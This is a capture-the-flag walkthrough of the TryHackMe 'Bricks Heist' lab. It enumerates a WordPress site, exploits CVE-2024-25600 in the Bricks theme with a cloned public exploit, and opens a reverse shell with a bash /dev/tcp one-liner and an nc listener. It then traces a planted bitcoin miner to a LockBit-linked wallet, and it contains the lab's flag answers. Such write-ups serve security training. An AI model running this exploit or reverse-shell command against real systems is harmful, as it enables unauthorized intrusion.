@@ -1,0 +1,397 @@
+Room: TryHack3m: Bricks Heist
+difficulty: Easy
+target: <ip>
+ Hello Hackers hoping you are doing well.This write-up is walkthrough of the 
+ lab [TryHack3M: Bricks Heist](https://https://tryhackme.com/room/tryhack3mbricksheist)
+
+so, lets start the proccess to complete the lab.
+
+first we have to add the ip-address bricks.thm to /etc/hosts.
+now, lets start with nmap scan 
+-------------------------------------------------------------------------------------------------------
+nmap command in terminal : 
+         nmap -sC -sV -p- <ip-address>
+--------------------------------------------------------------------------------------------------------
+result:
+PORT     STATE SERVICE  VERSION
+22/tcp   open  ssh      OpenSSH 8.2p1 Ubuntu 4ubuntu0.11 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   3072 96:a2:5c:14:69:72:15:5c:2f:5d:d9:53:9f:e7:3c:c4 (RSA)
+|   256 10:cd:93:b6:49:0d:ff:fa:d7:93:35:7f:3b:58:37:67 (ECDSA)
+|_  256 e8:ae:87:6b:f9:0b:04:25:cc:86:23:71:55:37:93:13 (ED25519)
+80/tcp   open  http     Python http.server 3.5 - 3.10
+|_http-server-header: WebSockify Python/3.8.10
+|_http-title: Error response
+443/tcp  open  ssl/http Apache httpd
+| http-methods: 
+|_  Supported Methods: GET HEAD POST OPTIONS
+|_ssl-date: TLS randomness does not represent time
+| tls-alpn: 
+|   h2
+|_  http/1.1
+|_http-generator: WordPress 6.5
+|_http-title: Brick by Brick
+|_http-server-header: Apache
+| ssl-cert: Subject: organizationName=Internet Widgits Pty Ltd/stateOrProvinceName=Some-State/countryName=US
+| Issuer: organizationName=Internet Widgits Pty Ltd/stateOrProvinceName=Some-State/countryName=US
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+| Not valid before: 2024-04-02T11:59:14
+| Not valid after:  2025-04-02T11:59:14
+| MD5:     f1df 99bc d5ab 5a5a 5709 5099 4add a385
+| SHA-1:   1f26 54bb e2c5 b4a1 1f62 5ea0 af00 0261 35da 23c3
+|_SHA-256: 6646 7120 90a1 f20f 69f0 5ea1 8f85 d9d4 baef e272 ff36 5253 2556 8bae 60e6 f43c
+| http-robots.txt: 1 disallowed entry 
+|_/wp-admin/
+3306/tcp open  mysql    MySQL (unauthorized)
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Read data files from: /usr/share/nmap
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Wed Dec 16 01:55:48 2026 -- 1 IP address (1 host up) scanned in 52.83 seconds
+-------------------------------------------------------------------------------------------------------
+then open the bricks.thm in browser.
+
+![[Screenshot 2026-12-16 132825.png]]
+
+then i tried opening /robots.txt
+  i show :
+  ==🟡User-agent: *==
+  ==🟡Disallow: /wp-admin/==
+  ==🟡Allow: /wp-admin/admin-ajax.php== --------------> shows "0"
+
+------------------------------------------------------------------------------------------------------------
+So i tried wpscan :
+i used ==🟡wpscan --url https://bricks.thm==
+in result in got:
+
+
+  _______________________________________________________________
+         __          _______   _____
+         \ \        / /  __ \ / ____|
+          \ \  /\  / /| |__) | (___   ___  __ _ _ __ ®
+           \ \/  \/ / |  ___/ \___ \ / __|/ _` | '_ \
+            \  /\  /  | |     ____) | (__| (_| | | | |
+             \/  \/   |_|    |_____/ \___|\__,_|_| |_|
+
+         WordPress Security Scanner by the WPScan Team
+                         Version 3.8.28
+       Sponsored by Automattic - https://automattic.com/
+       @_WPScan_, @ethicalhack3r, @erwan_lr, @firefart
+_______________________________________________________________
+
+[+] URL: https://bricks.thm/ ip-address]
+[+] Started: Wed Dec 16 07:29:17 2026
+
+Interesting Finding(s):
+
+[+] Headers
+ | Interesting Entry: server: Apache
+ | Found By: Headers (Passive Detection)
+ | Confidence: 100%
+
+[+] robots.txt found: https://bricks.thm/robots.txt
+ | Interesting Entries:
+ |  - /wp-admin/
+ |  - /wp-admin/admin-ajax.php
+ | Found By: Robots Txt (Aggressive Detection)
+ | Confidence: 100%
+
+[+] XML-RPC seems to be enabled: https://bricks.thm/xmlrpc.php
+ | Found By: Direct Access (Aggressive Detection)
+ | Confidence: 100%
+ | References:
+ |  - http://codex.wordpress.org/XML-RPC_Pingback_API
+ |  - https://www.rapid7.com/db/modules/auxiliary/scanner/http/wordpress_ghost_scanner/
+ |  - https://www.rapid7.com/db/modules/auxiliary/dos/http/wordpress_xmlrpc_dos/
+ |  - https://www.rapid7.com/db/modules/auxiliary/scanner/http/wordpress_xmlrpc_login/
+ |  - https://www.rapid7.com/db/modules/auxiliary/scanner/http/wordpress_pingback_access/
+
+[+] WordPress readme found: https://bricks.thm/readme.html
+ | Found By: Direct Access (Aggressive Detection)
+ | Confidence: 100%
+
+[+] The external WP-Cron seems to be enabled: https://bricks.thm/wp-cron.php
+ | Found By: Direct Access (Aggressive Detection)
+ | Confidence: 60%
+ | References:
+ |  - https://www.iplocation.net/defend-wordpress-from-ddos
+ |  - https://github.com/wpscanteam/wpscan/issues/1299
+
+[+] WordPress version 6.5 identified (Insecure, released on 2024-04-02).
+ | Found By: Rss Generator (Passive Detection)
+ |  - https://bricks.thm/feed/, <generator>https://wordpress.org/?v=6.5</generator>
+ |  - https://bricks.thm/comments/feed/, <generator>https://wordpress.org/?v=6.5</generator>
+
+[+] WordPress theme in use: bricks
+ | Location: https://bricks.thm/wp-content/themes/bricks/
+ | Readme: https://bricks.thm/wp-content/themes/bricks/readme.txt
+ | Style URL: https://bricks.thm/wp-content/themes/bricks/style.css
+ | Style Name: Bricks
+ | Style URI: https://bricksbuilder.io/
+ | Description: Visual website builder for WordPress....
+ | Author: Bricks
+ | Author URI: https://bricksbuilder.io/
+ |
+ | Found By: Urls In Homepage (Passive Detection)
+ | Confirmed By: Urls In 404 Page (Passive Detection)
+ |
+ | Version: 1.9.5 (80% confidence)
+ | Found By: Style (Passive Detection)
+ |  - https://bricks.thm/wp-content/themes/bricks/style.css, Match: 'Version: 1.9.5'
+
+[+] Enumerating All Plugins (via Passive Methods)
+
+[i] No plugins Found.
+
+[+] Enumerating Config Backups (via Passive and Aggressive Methods)
+ Checking Config Backups - Time: 00:00:05 <=> (137 / 137) 100.00% Time: 00:00:05
+
+[i] No Config Backups Found.
+
+[!] No WPScan API Token given, as a result vulnerability data has not been output.
+[!] You can get a free API token with 25 daily requests by registering at https://wpscan.com/register
+
+[+] Finished: Wed Dec 16 07:29:29 2026
+[+] Requests Done: 170
+[+] Cached Requests: 7
+[+] Data Sent: 41.448 KB
+[+] Data Received: 110.502 KB
+[+] Memory used: 281.02 MB
+[+] Elapsed time: 00:00:12
+-------------------------------------------------------------------------------------------------------------
+I focused on the result "Bricks Version 1.9.5" and This led me to CVE-2024-25600.
+ so by searching the exploit of bricks version 1.9.5 i got the software to exploit.
+
+i downloaded the exploit by git clone https://github.com/K3ysTr0K3R/CVE-2024-25600-EXPLOIT.git
+ and used it:
+ ------------------------------------------------------------------------------------------------------------
+python CVE-2024-25600-EXPLOIT.py -u https://bricks.thm
+and i got:
+python CVE-2024-25600.py -u https://bricks.thm
+
+   _______    ________    ___   ____ ___  __ __       ___   ___________ ____  
+____
+  / ____/ |  / / ____/   |__ \ / __ \__ \/ // /      |__ \ / ____/ ___// __ \/ 
+__ \
+ / /    | | / / __/________/ // / / /_/ / // /_________/ //___ \/ __ \/ / / / / 
+/ /
+/ /___  | |/ / /__/_____/ __// /_/ / __/__  __/_____/ __/____/ / /_/ / /_/ / /_/
+/
+\____/  |___/_____/    /____/\____/____/ /_/       
+/____/_____/\____/\____/\____/
+    
+Coded By: K3ysTr0K3R --> Hello, Friend!
+
+[*] Checking if the target is vulnerable
+[+] The target is vulnerable
+[*] Initiating exploit against: https://bricks.thm
+[*] Initiating interactive shell
+[+] Interactive shell opened successfully
+Shell> ls
+650c844110baced87e1606453b93f22a.txt
+index.php
+kod
+license.txt
+phpmyadmin
+readme.html
+wp-activate.php
+wp-admin
+wp-blog-header.php
+wp-comments-post.php
+wp-config-sample.php
+wp-config.php
+wp-content
+wp-cron.php
+wp-includes
+wp-links-opml.php
+wp-load.php
+wp-login.php
+wp-mail.php
+wp-settings.php
+wp-signup.php
+wp-trackback.php
+xmlrpc.php
+
+Shell> help
+
+Deprecated: Exception::__construct(): Passing null to parameter #1 ($message) of type string is deprecated in /data/www/default/wp-content/themes/bricks/includes/elements/code.php(174) : eval()'d code on line 1
+
+Shell> cat 650c844110baced87e1606453b93f22a.txt
+THM{fl46_650c844110baced87e1606453b93f22a}
+
+Shell> 
+------------------------------------------------------------------------------------------------------------
+Q1.What is the content of the hidden .txt file in the web folder?
+Answer 1 :THM{fl46_650c844110baced87e1606453b93f22a}
+------------------------------------------------------------------------------------------------------------
+ now for the reverse shell i used the receiver: [ nc -lvnp 4444]
+ and in the shell  i used [ bash -c 'exec bash -i &>/dev/tcp/[ip-Address][port] <&1' ]
+
+and i got the reverse shell in my attack machine
+-------------------------------------------------------------------------------------------------------------
+nc -lvnp 4444
+Listening on 0.0.0.0 4444
+Connection received on 10.48.138.94 33276
+bash: cannot set terminal process group (1330): Inappropriate ioctl for device
+bash: no job control in this shell
+apache@ip-10-48-138-94:/data/www/default$ ls
+ls
+650c844110baced87e1606453b93f22a.txt
+index.php
+kod
+license.txt
+phpmyadmin
+readme.html
+wp-activate.php
+wp-admin
+wp-blog-header.php
+wp-comments-post.php
+wp-config-sample.php
+wp-config.php
+wp-content
+wp-cron.php
+wp-includes
+wp-links-opml.php
+wp-load.php
+wp-login.php
+wp-mail.php
+wp-settings.php
+wp-signup.php
+wp-trackback.php
+xmlrpc.php
+-----------------------------------------------------------------------------------------------------------
+Q2. What is the name of the suspicious process?
+-----------------------------------------------------------------------------------------------------------
+apache@ip-10-48-138-43:/data/www/default$ systemctl | grep running
+systemctl | grep running
+  proc-sys-fs-binfmt_misc.automount                                       loaded active     running   Arbitrary Executable File Formats File System Automount Point                
+  acpid.path                                                              loaded active     running   ACPI Events Check                                                            
+  init.scope                                                              loaded active     running   System and Service Manager                                                   
+  session-c1.scope                                                        loaded active     running   Session c1 of user lightdm                                                   
+  accounts-daemon.service                                                 loaded active     running   Accounts Service                                                             
+  acpid.service                                                           loaded active     running   ACPI event daemon                                                            
+  anacron.service                                                         loaded active     running   Run anacron jobs                                                             
+  atd.service                                                             loaded active     running   Deferred execution scheduler                                                 
+  avahi-daemon.service                                                    loaded active     running   Avahi mDNS/DNS-SD Stack                                                      
+  badr.service                                                            loaded active     running   Badr Service                                                                 
+  cron.service                                                            loaded active     running   Regular background program processing daemon                                 
+  cups-browsed.service                                                    loaded active     running   Make remote CUPS printers available locally                                  
+  cups.service                                                            loaded active     running   CUPS Scheduler                                                               
+  dbus.service                                                            loaded active     running   D-Bus System Message Bus                                                     
+  getty@tty1.service                                                      loaded active     running   Getty on tty1                                                                
+  httpd.service                                                           loaded active     running   LSB: starts Apache Web Server                                                
+  irqbalance.service                                                      loaded active     running   irqbalance daemon                                                            
+  kerneloops.service                                                      loaded active     running   Tool to automatically collect and submit kernel crash signatures             
+  lightdm.service                                                         loaded active     running   Light Display Manager                                                        
+  ModemManager.service                                                    loaded active     running   Modem Manager                                                                
+  multipathd.service                                                      loaded active     running   Device-Mapper Multipath Device Controller                                    
+  mysqld.service                                                          loaded active     running   LSB: start and stop MySQL                                                    
+  networkd-dispatcher.service                                             loaded active     running   Dispatcher daemon for systemd-networkd                                       
+  NetworkManager.service                                                  loaded active     running   Network Manager                                                              
+  polkit.service                                                          loaded active     running   Authorization Manager                                                        
+  rsyslog.service                                                         loaded active     running   System Logging Service                                                       
+  rtkit-daemon.service                                                    loaded active     running   RealtimeKit Scheduling Policy Service                                        
+  serial-getty@ttyS0.service                                              loaded active     running   Serial Getty on ttyS0                                                        
+  snap.amazon-ssm-agent.amazon-ssm-agent.service                          loaded active     running   Service for snap application amazon-ssm-agent.amazon-ssm-agent               
+  snapd.service                                                           loaded active     running   Snap Daemon                                                                  
+  ssh.service                                                             loaded active     running   OpenBSD Secure Shell server                                                  
+  switcheroo-control.service                                              loaded active     running   Switcheroo Control Proxy service                                             
+  systemd-journald.service                                                loaded active     running   Journal Service                                                              
+  systemd-logind.service                                                  loaded active     running   Login Service                                                                
+  systemd-networkd.service                                                loaded active     running   Network Service                                                              
+  systemd-resolved.service                                                loaded active     running   Network Name Resolution                                                      
+  systemd-timesyncd.service                                               loaded active     running   Network Time Synchronization                                                 
+  systemd-udevd.service                                                   loaded active     running   udev Kernel Device Manager                                                   
+  ==🟡ubuntu.service                                                          loaded active     running  TRYHACK3M==                                                                    
+  udisks2.service                                                         loaded active     running   Disk Manager                                                                 
+  unattended-upgrades.service                                             loaded active     running   Unattended Upgrades Shutdown                                                 
+  upower.service                                                          loaded active     running   Daemon for power management                                                  
+  user@1000.service                                                       loaded active     running   User Manager for UID 1000                                                    
+  user@114.service                                                        loaded active     running   User Manager for UID 114                                                     
+  whoopsie.service                                                        loaded active     running   crash report submission daemon                                               
+  wpa_supplicant.service                                                  loaded active     running   WPA supplicant                                                               
+  acpid.socket                                                            loaded active     running   ACPID Listen Socket                                                          
+  avahi-daemon.socket                                                     loaded active     running   Avahi mDNS/DNS-SD Stack Activation Socket                                    
+  cups.socket                                                             loaded active     running   CUPS Scheduler                                                               
+  dbus.socket                                                             loaded active     running   D-Bus System Message Bus Socket                                              
+  multipathd.socket                                                       loaded active     running   multipathd control socket                                                    
+  snapd.socket                                                            loaded active     running   Socket activation for snappy daemon                                          
+  syslog.socket                                                           loaded active     running   Syslog Socket                                                                
+  systemd-journald-audit.socket                                           loaded active     running   Journal Audit Socket                                                         
+  systemd-journald-dev-log.socket                                         loaded active     running   Journal Socket (/dev/log)                                                    
+  systemd-journald.socket                                                 loaded active     running   Journal Socket                                                               
+  systemd-networkd.socket                                                 loaded active     running   Network Service Netlink Socket                                               
+  systemd-udevd-control.socket                                            loaded active     running   udev Control Socket                                                          
+  systemd-udevd-kernel.socket                                             loaded active     running   udev Kernel Socket                                                           
+  anacron.timer                                                           loaded active     running   Trigger anacron every hour 
+---------------------------------------------------------------------------------------------------
+I got the "ubuntu.service       loaded active     running  TRYHACK3M" looks different to me,  after digging more into it. i cat the ubuntu.service and I got the name of the suspicious process as nm-inet-dialog. "/lib/NetworkManager/nm-inet-dialog"
+---------------------------------------------------------------------------------------------------
+apache@ip-10-48-138-94:/data/www/default$ systemctl cat ubuntu.service
+# /etc/systemd/system/ubuntu.service
+[Unit]
+Description=TRYHACK3M
+
+[Service]
+Type=simple
+ExecStart=/lib/NetworkManager/nm-inet-dialog
+Restart=on-failure
+
+[Install]
+WantedBy=multi-user.target
+---------------------------------------------------------------------------------------------------
+answer 2: nm-inet-dialog
+--------------------------------------------------------------------------------------------------
+Q3. What is the service name affiliated with the suspicious process?
+answer 3 : ubuntu.service
+--------------------------------------------------------------------------------------------------
+looking more deep into the file path:
+apache@ip-10-48-138-94:/data/www/default$ cd /lib/NetworkManager/nm-inet-dialog | ls
+in result i got "inet.conf"
+                                
+Q4. What is the log file name of the miner instance?
+answer 4 : inet.conf
+---------------------------------------------------------------------------------------------------
+apache@ip-10-48-138-94:/data/www/default$ head -n 13 inet.conf
+head -n 13 inet.conf
+ID: 5757314e65474e5962484a4f656d787457544e424e574648555446684d3070735930684b616c70555a7a566b52335276546b686b65575248647a525a57466f77546b64334d6b347a526d685a6255313459316873636b35366247315a4d304531595564476130355864486c6157454a3557544a564e453959556e4a685246497a5932355363303948526a4a6b52464a7a546d706b65466c525054303d
+2024-04-08 10:46:04,743 [*] confbak: Ready!
+2024-04-08 10:46:04,743 [*] Status: Mining!
+2024-04-08 10:46:08,745 [*] Miner()
+2024-04-08 10:46:08,745 [*] Bitcoin Miner Thread Started
+2024-04-08 10:46:08,745 [*] Status: Mining!
+2024-04-08 10:46:10,747 [*] Miner()
+2024-04-08 10:46:12,748 [*] Miner()
+2024-04-08 10:46:14,751 [*] Miner()
+2024-04-08 10:46:16,753 [*] Miner()
+2024-04-08 10:46:18,755 [*] Miner()
+2024-04-08 10:46:20,757 [*] Miner()
+2024-04-08 10:46:22,760 [*] Miner()
+-------------------------------------------------------------------------------------------------------------
+Q5. What is the wallet address of the miner instance?
+ ID:5757314e65474e5962484a4f656d787457544e424e574648555446684d3070735930684b616c70555a7a566b52335276546b686b65575248647a525a57466f77546b64334d6b347a526d685a6255313459316873636b35366247315a4d304531595564476130355864486c6157454a3557544a564e453959556e4a685246497a5932355363303948526a4a6b52464a7a546d706b65466c525054303d
+The I got is the hash of the wallet address, I went to "cyberchef" and crack the hash and in result i got "bc1qyk79fcp9hd5kreprce89tkh4wrtl8avt4l67qabc1qyk79fcp9had5kreprce89tkh4wrtl8avt4l67qa" 
+
+which is the 2 wallet addresses 
+"bc1qyk79fcp9hd5kreprce89tkh4wrtl8avt4l67qa"
+"bc1qyk79fcp9had5kreprce89tkh4wrtl8avt4l67qa"
+
+To check if they are valid, I went to the website [https://www.blockchain.com/explorer/]
+The second one was not valid but the first one was and that is the wallet address of the miner instance.
+
+Answer 5: "bc1qyk79fcp9hd5kreprce89tkh4wrtl8avt4l67qa"
+-------------------------------------------------------------------------------------------------------------
+Q6. The wallet address used has been involved in transactions between wallets belonging to which threat group?
+
+To determine the threat group, we searched for the transactions related to our target wallet. and I got "32pTjxTNi7snk8sodrgfmdKao3DEn1nVJM".
+
+I search for the wallet address “32pTjxTNi7snk8sodrgfmdKao3DEn1nVJM” and got the website
+[https://ofac.treasury.gov/recent-actions/20240220]
+
+and it says :United States Sanctions Affiliates of Russia-Based LockBit Ransomware Group
+
+Answer: LockBit
+                            
+---------------------------------------THANK-YOU--------------------------------------      happy hacking :)  
